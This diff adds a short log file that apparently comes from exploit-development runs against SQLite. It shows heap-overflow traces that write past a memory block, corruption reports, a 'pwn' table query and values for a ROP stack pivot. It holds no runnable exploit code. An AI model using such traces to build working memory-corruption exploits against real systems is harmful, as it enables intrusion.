@@ -1,0 +1,12 @@
+VACUUM main INTO '/tmp/vdbe-rop/pivot/pivot_out.db': rc=11 extended=11 err=database disk image is malformed
+XZ_PIVOT_CANARY=0x726e40000000 low=40000000
+XZ_FAKE_LEAF_ADDR=0x5353a0
+XZOVERFLOW rowid=96636752685 out.p=0x726ef7d16400 out.n=1018 nSpace=1024 block=1024 zone=tiny chunk=17 bidx=1 len=108 write_end=1126 beyond_block=102 src_head=81540203030365000000020000002d0400003fffffdc00000000000000000000
+XZOVERFLOW rowid=96636752685 out.p=0x726ef7d16400 out.n=1018 nSpace=1024 block=1024 zone=tiny chunk=17 bidx=1 len=108 write_end=1126 beyond_block=102 src_head=81540203030365000000020000002d0400003fffffdc00000000000000000000
+XZOVERFLOW rowid=96636752685 out.p=0x726ef7d16400 out.n=1018 nSpace=1024 block=1024 zone=tiny chunk=17 bidx=1 len=108 write_end=1126 beyond_block=102 src_head=81540203030365000000020000002d0400003fffffdc00000000000000000000
+NBCORRUPT lineno=74595 ra=0x480bbc
+NBCORRUPT lineno=74827 ra=0x445f44
+NBCORRUPT lineno=74984 ra=0x4461e4
+NBSTEP rc=11 pc=0 nOp=58 zSql=CREATE TABLE IF NOT EXISTS pwn AS SELECT count(*) FROM n CROSS JOIN ft('a*')
+NBSTEP rc=11 pc=0 nOp=5 zSql=VACUUM main INTO '/tmp/vdbe-rop/pivot/pivot_out.db'
+XZ_PIVOT_VALUE=cafebabe
